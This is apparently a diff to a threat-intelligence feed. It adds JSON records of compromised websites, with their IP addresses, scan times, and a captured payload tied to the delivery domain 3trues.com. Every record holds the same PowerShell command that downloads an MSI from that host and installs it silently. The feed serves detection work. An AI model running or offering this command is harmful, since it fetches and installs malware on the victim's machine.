@@ -680,5 +680,407 @@
     ],
     "ReportId": "cmxq9mi13016n0omlmmo2utf8",
     "ScannedAt": "2026-12-16T15:08:33.930000+00:00"
+  },
+  {
+    "UrlDomain": "visionpresident.com",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "192.124.249.133"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqb129u02f30omlh91djqg3",
+    "ScannedAt": "2026-12-16T15:47:52.974000+00:00"
+  },
+  {
+    "UrlDomain": "mundusmirabilis.lt",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "79.98.28.105"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqb0p6202db0omlc5oexpxa",
+    "ScannedAt": "2026-12-16T15:47:35.962000+00:00"
+  },
+  {
+    "UrlDomain": "geoinvento.com.br",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "162.241.2.208"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqaykpx02ci0omlr8i8gchf",
+    "ScannedAt": "2026-12-16T15:45:56.924000+00:00"
+  },
+  {
+    "UrlDomain": "famlang.com.ng",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "102.212.246.83"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqaybf902a80omlcr0wtks6",
+    "ScannedAt": "2026-12-16T15:45:44.795000+00:00"
+  },
+  {
+    "UrlDomain": "pshsc.edu.bd",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "49.12.82.48"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqawm1t02560omlpqc8hlrl",
+    "ScannedAt": "2026-12-16T15:44:25.279000+00:00"
+  },
+  {
+    "UrlDomain": "marketingbag.com.br",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "192.185.211.135"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqavnm3023q0omlaqrhmzbv",
+    "ScannedAt": "2026-12-16T15:43:40.625000+00:00"
+  },
+  {
+    "UrlDomain": "pq-world.de",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "85.13.145.170"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqatt8x022m0omljra7v865",
+    "ScannedAt": "2026-12-16T15:42:14.482000+00:00"
+  },
+  {
+    "UrlDomain": "justsixdays.com",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "75.119.206.227"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqarwba01zn0oml0r04d149",
+    "ScannedAt": "2026-12-16T15:40:45.322000+00:00"
+  },
+  {
+    "UrlDomain": "guilhermeeto.com.br",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "108.167.188.92"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqarpba01yq0omlgrxy685h",
+    "ScannedAt": "2026-12-16T15:40:36.174000+00:00"
+  },
+  {
+    "UrlDomain": "alexandertherapy.com",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "192.124.249.75"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqaqb7101xm0omlo9ro35bz",
+    "ScannedAt": "2026-12-16T15:39:31.266000+00:00"
+  },
+  {
+    "UrlDomain": "handprint.dk",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "46.30.213.182"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqapjlt01x10oml4cczhv23",
+    "ScannedAt": "2026-12-16T15:38:55.489000+00:00"
+  },
+  {
+    "UrlDomain": "joygatehotels.com",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "198.54.114.254"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqaomy601vp0omlimbk7d84",
+    "ScannedAt": "2026-12-16T15:38:13.197000+00:00"
+  },
+  {
+    "UrlDomain": "elastretch.org",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "3trues.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqaoj5q01u50omll75up6j6",
+    "ScannedAt": "2026-12-16T15:38:08.244000+00:00"
+  },
+  {
+    "UrlDomain": "karaswilliams.com",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "162.241.252.146"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqalt7i01t50oml4vsl7a2g",
+    "ScannedAt": "2026-12-16T15:36:01.320000+00:00"
+  },
+  {
+    "UrlDomain": "skaniostrasos.lt",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "79.98.29.36"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqal7li01ry0omljm9xhiuq",
+    "ScannedAt": "2026-12-16T15:35:33.154000+00:00"
+  },
+  {
+    "UrlDomain": "gamboaviagens.com.br",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "162.241.2.82"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqakn0q01qe0oml7afjagqw",
+    "ScannedAt": "2026-12-16T15:35:06.644000+00:00"
+  },
+  {
+    "UrlDomain": "tmvirtual.com.br",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "162.241.2.238"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqaj59201pp0omlp2xq5hex",
+    "ScannedAt": "2026-12-16T15:33:56.954000+00:00"
+  },
+  {
+    "UrlDomain": "fusswaesche.de",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "85.13.163.247"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqaiyf001p60oml1vle69ec",
+    "ScannedAt": "2026-12-16T15:33:48.112000+00:00"
+  },
+  {
+    "UrlDomain": "socfest.hu",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "5.189.161.179"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqahyvn01nb0omlqjbqk373",
+    "ScannedAt": "2026-12-16T15:33:01.995000+00:00"
+  },
+  {
+    "UrlDomain": "mirjanarajic.de",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "85.13.140.197"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqahugf01n10omlyxukhghk",
+    "ScannedAt": "2026-12-16T15:32:56.321000+00:00"
+  },
+  {
+    "UrlDomain": "tobi-asz.hu",
+    "DeliveryUrl": [
+      "3trues.com"
+    ],
+    "PayloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "IP": [
+      "78.24.186.235"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://3trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://3trues.com/x"
+    ],
+    "ReportId": "cmxqahdh301md0omliagng4os",
+    "ScannedAt": "2026-12-16T15:32:34.238000+00:00"
   }
 ]
